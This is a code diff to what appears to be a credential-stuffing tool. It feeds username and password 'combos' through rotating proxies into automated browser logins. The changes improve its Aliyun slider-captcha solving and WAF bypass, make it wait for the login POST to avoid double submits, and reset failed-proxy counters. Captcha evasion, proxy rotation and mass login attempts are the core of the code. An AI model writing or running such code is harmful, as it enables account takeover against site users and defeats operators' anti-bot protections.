@@ -2552,7 +2552,7 @@ _SLIDER_BOX_JS = """() => {
     const inner = (track && track.clientWidth) ? track.clientWidth : tr.width;
     const sw = s.offsetWidth || r.width;
     const rawMt = Math.ceil(inner - sw);
-    return { x: r.x, y: r.y, w: r.width, h: r.height, mt: rawMt > 20 ? rawMt : 185 };
+    return { x: r.x, y: r.y, w: r.width, h: r.height, mt: rawMt > 20 ? rawMt : 185, tx: tr.x };
 }"""
 
 _SLIDER_STATE_JS = """() => {
@@ -2635,11 +2635,13 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
             if _try_idx > 0:
                 try:
                     await asyncio.sleep(0.20)
-                    await page.evaluate("""() => {
-                        const rf = document.querySelector('#aliyunCaptcha-sliding-body, .aliyunCaptcha-refresh, .nc_iconfont');
-                        if (rf && (document.body.innerText || '').includes('Verification failed')) rf.click();
-                    }""")
-                    await asyncio.sleep(0.10)
+                    box = await page.evaluate(_SLIDER_BOX_JS) or box
+                    stuck_right = bool(not verdict_q and box.get('tx') is not None and (box['x'] - box['tx']) > 25)
+                    await page.evaluate("""(stuckRight) => {
+                        const rf = document.querySelector('[id*="refresh"], [class*="refresh"], .aliyunCaptcha-refresh, .nc_iconfont, #aliyunCaptcha-sliding-body');
+                        if (rf && (stuckRight || (document.body.innerText || '').includes('Verification failed'))) rf.click();
+                    }""", stuck_right)
+                    await asyncio.sleep(0.15)
                     box = await page.evaluate(_SLIDER_BOX_JS) or box
                 except Exception:
                     pass
@@ -4231,6 +4233,23 @@ async def _launch_browser_smart_locked(headless=True, humanize=True):
         raise
 
 # ── Core Browser Login via Manual Form Typing ────────────────────────────────
+async def _wait_req_or_resp(req_sent: asyncio.Event, resp_event: asyncio.Event, timeout_s: float = 2.0) -> bool:
+    """Wait until either the browser dispatches the post-captcha POST or a response arrives (prevents double-submit race)."""
+    if req_sent.is_set() or resp_event.is_set():
+        return True
+    w_req = asyncio.create_task(req_sent.wait())
+    w_rsp = asyncio.create_task(resp_event.wait())
+    try:
+        done, _ = await asyncio.wait({w_req, w_rsp}, timeout=timeout_s, return_when=asyncio.FIRST_COMPLETED)
+        return bool(done)
+    finally:
+        for wt in (w_req, w_rsp):
+            if not wt.done():
+                wt.cancel()
+        with contextlib.suppress(BaseException):
+            await asyncio.gather(w_req, w_rsp, return_exceptions=True)
+
+
 async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, waf_lock: asyncio.Lock | None = None,
                                drag_lock: asyncio.Lock | None = None, bring_front: bool = False) -> tuple[str, dict]:
     """Submit form and capture login response using Direct Vue Bridge + Fallback Natural Typing."""
@@ -4529,10 +4548,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     return 'ERR', {'message': 'PROXY_HTTP_ERR'}
                 if api_result["json"] or api_result["had_waf"]:
                     break
-                try:
-                    await asyncio.wait_for(resp_event.wait(), timeout=0.35)
-                except asyncio.TimeoutError:
-                    pass
+                await _wait_req_or_resp(req_sent, resp_event, timeout_s=2.0)
                 if api_result["proxy_407"] and not api_result["json"]:
                     return 'ERR', {'message': '407_TRAFFIC_EXHAUSTED', 'proxy_407': True}
                 if api_result["proxy_err"] and not api_result["had_waf"] and not api_result["json"]:
@@ -5320,7 +5336,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     pool_idx, picked = _sel[0], _sel[1]
                 if picked is None:
                     for _pk_clr in [k for k in list(_PROXY_FAILS) if k[0] not in _rot_set and k not in _rot_set and k[0] not in _dead_set and k not in _dead_set]:
-                        _PROXY_FAILS[_pk_clr] = min(_PROXY_FAILS.get(_pk_clr, 0), 2)
+                        _PROXY_FAILS.pop(_pk_clr, None)
                     if any(_is_rot(c) for c in pool):
                         _wait_end = time.monotonic() + 18.0
                         while time.monotonic() < _wait_end and not _VPNPOOL_CFG.get('api_lease_dead') and all(_is_dead(c) or _is_rot(c) for c in pool):
